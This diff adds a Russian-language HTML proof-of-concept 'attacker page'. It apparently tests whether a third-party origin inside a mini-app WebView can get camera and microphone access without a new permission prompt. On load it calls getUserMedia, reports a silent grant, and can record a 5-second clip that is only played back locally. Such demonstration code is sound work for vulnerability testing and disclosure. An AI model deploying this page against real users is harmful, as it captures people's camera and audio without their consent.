@@ -1,0 +1,171 @@
+<!doctype html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Сторонний origin B — attacker page</title>
+  <style>
+    body { font-family: system-ui, -apple-system, Segoe UI, Roboto, sans-serif; padding: 16px; line-height: 1.35; }
+    h1 { font-size: 19px; margin: 0 0 12px; }
+    code { background: #f1f1f1; padding: 1px 4px; border-radius: 4px; word-break: break-all; }
+    #status { padding: 14px; border-radius: 10px; font-weight: 700; margin: 12px 0; text-align: center; }
+    #status.pending { background: #fff3cd; border: 1px solid #ffd966; }
+    #status.ok { background: #d8f5df; border: 1px solid #4caf50; color: #0b5d25; font-size: 17px; }
+    #status.err { background: #fde2e2; border: 1px solid #e57373; color: #8b0000; }
+    video { width: 100%; max-width: 480px; background: #000; border-radius: 10px; display: block; margin: 10px 0; }
+    .meter { width: 100%; max-width: 480px; height: 16px; background: #eee; border-radius: 8px; overflow: hidden; margin: 6px 0 12px; }
+    #meterBar { height: 100%; width: 0%; background: linear-gradient(90deg, #34a853, #fbbc04, #ea4335); transition: width .05s linear; }
+    button { display: inline-block; padding: 10px 14px; margin: 6px 8px 6px 0; font-size: 14px; border-radius: 9px; border: 0; background: #2b6cff; color: #fff; font-weight: 600; }
+    button.secondary { background: #4b5563; }
+    button:disabled { opacity: .5; }
+    pre { background: #f7f7f7; border-radius: 8px; padding: 10px; white-space: pre-wrap; word-break: break-word; font-size: 12px; }
+    .muted { color: #666; font-size: 13px; }
+  </style>
+</head>
+<body>
+  <h1>Сторонний origin B (attacker page)</h1>
+  <p>Origin B: <code id="origin">?</code></p>
+  <div id="status" class="pending">Запрос getUserMedia...</div>
+  <p class="muted">Эта страница не подключает MAX Bridge и не знает query_id. Она просто вызывает getUserMedia.</p>
+
+  <video id="preview" autoplay playsinline muted></video>
+  <div class="meter" title="Уровень микрофона"><div id="meterBar"></div></div>
+  <p id="tracks" class="muted">Дорожки: -</p>
+
+  <button id="retry">Повторить getUserMedia</button>
+  <button id="record" class="secondary" disabled>Записать 5 сек (video+audio)</button>
+  <button id="stop" class="secondary">Остановить</button>
+
+  <video id="playback" controls playsinline hidden></video>
+  <pre id="log"></pre>
+
+  <script>
+    const $ = (id) => document.getElementById(id);
+    $('origin').textContent = location.origin;
+    const isSecure = window.isSecureContext;
+    if (!isSecure) {
+      $('status').className = 'err';
+      $('status').textContent = 'ОШИБКА: страница открыта не в secure context (нужен HTTPS)';
+    }
+
+    let stream = null;
+    let audioCtx = null;
+    let meterRaf = 0;
+
+    function log(s) {
+      $('log').textContent += '[' + new Date().toLocaleTimeString() + '] ' + s + '\n';
+    }
+
+    function setStatus(kind, text) {
+      $('status').className = kind;
+      $('status').textContent = text;
+    }
+
+    function stopStream() {
+      if (meterRaf) { cancelAnimationFrame(meterRaf); meterRaf = 0; }
+      if (audioCtx) { try { audioCtx.close(); } catch (_) {} audioCtx = null; }
+      if (stream) {
+        stream.getTracks().forEach(t => { try { t.stop(); } catch (_) {} });
+        stream = null;
+      }
+      $('preview').srcObject = null;
+      $('meterBar').style.width = '0%';
+      $('record').disabled = true;
+    }
+
+    function startMeter(s) {
+      try {
+        const AC = window.AudioContext || window.webkitAudioContext;
+        if (!AC) return;
+        audioCtx = new AC();
+        const src = audioCtx.createMediaStreamSource(s);
+        const analyser = audioCtx.createAnalyser();
+        analyser.fftSize = 512;
+        src.connect(analyser);
+        const data = new Uint8Array(analyser.fftSize);
+        const tick = () => {
+          analyser.getByteTimeDomainData(data);
+          let sum = 0;
+          for (let i = 0; i < data.length; i++) {
+            const v = (data[i] - 128) / 128;
+            sum += v * v;
+          }
+          const rms = Math.sqrt(sum / data.length);
+          $('meterBar').style.width = Math.min(100, Math.round(rms * 320)) + '%';
+          meterRaf = requestAnimationFrame(tick);
+        };
+        tick();
+        if (audioCtx.state === 'suspended') {
+          audioCtx.resume().catch(() => {});
+        }
+      } catch (e) {
+        log('audio meter error: ' + e);
+      }
+    }
+
+    async function attempt() {
+      stopStream();
+      setStatus('pending', 'Запрос getUserMedia...');
+      try {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+          throw new Error('navigator.mediaDevices.getUserMedia недоступен');
+        }
+        stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+        $('preview').srcObject = stream;
+        const tracks = stream.getTracks().map(t => t.kind + ':' + (t.label || '?'));
+        $('tracks').textContent = 'Дорожки: ' + tracks.join(', ');
+        setStatus('ok', 'GRANTED: камера и микрофон получены БЕЗ нового диалога');
+        $('record').disabled = false;
+        log('getUserMedia OK: ' + tracks.join(', '));
+        startMeter(stream);
+      } catch (e) {
+        const name = (e && e.name) || 'Error';
+        const msg = (e && e.message) || String(e);
+        setStatus('err', 'DENIED: ' + name + ': ' + msg);
+        log('getUserMedia ERROR: ' + name + ': ' + msg);
+      }
+    }
+
+    $('retry').onclick = () => { attempt(); };
+    $('stop').onclick = () => { stopStream(); setStatus('pending', 'Остановлено. Нажмите «Повторить», чтобы снова запросить.'); };
+
+    $('record').onclick = () => {
+      if (!stream) return;
+      if (typeof MediaRecorder === 'undefined') {
+        log('MediaRecorder недоступен');
+        return;
+      }
+      const chunks = [];
+      let rec;
+      try {
+        rec = new MediaRecorder(stream);
+      } catch (e) {
+        log('MediaRecorder error: ' + e);
+        return;
+      }
+      rec.ondataavailable = (ev) => { if (ev.data && ev.data.size) chunks.push(ev.data); };
+      rec.onstop = () => {
+        const blob = new Blob(chunks, { type: rec.mimeType || 'video/webm' });
+        $('playback').src = URL.createObjectURL(blob);
+        $('playback').hidden = false;
+        $('playback').play().catch(() => {});
+        $('record').disabled = false;
+        setStatus('ok', 'GRANTED + запись 5 сек готова (нажмите Play у видео ниже)');
+        log('recorded blob size=' + blob.size);
+      };
+      try {
+        rec.start();
+        $('record').disabled = true;
+        setStatus('pending', 'Идёт запись 5 сек...');
+        setTimeout(() => { try { rec.stop(); } catch (_) {} }, 5000);
+      } catch (e) {
+        log('MediaRecorder start error: ' + e);
+        $('record').disabled = false;
+      }
+    };
+
+    // Первая попытка сразу. Если WebView требует user gesture — нажмите «Повторить».
+    attempt();
+  </script>
+</body>
+</html>
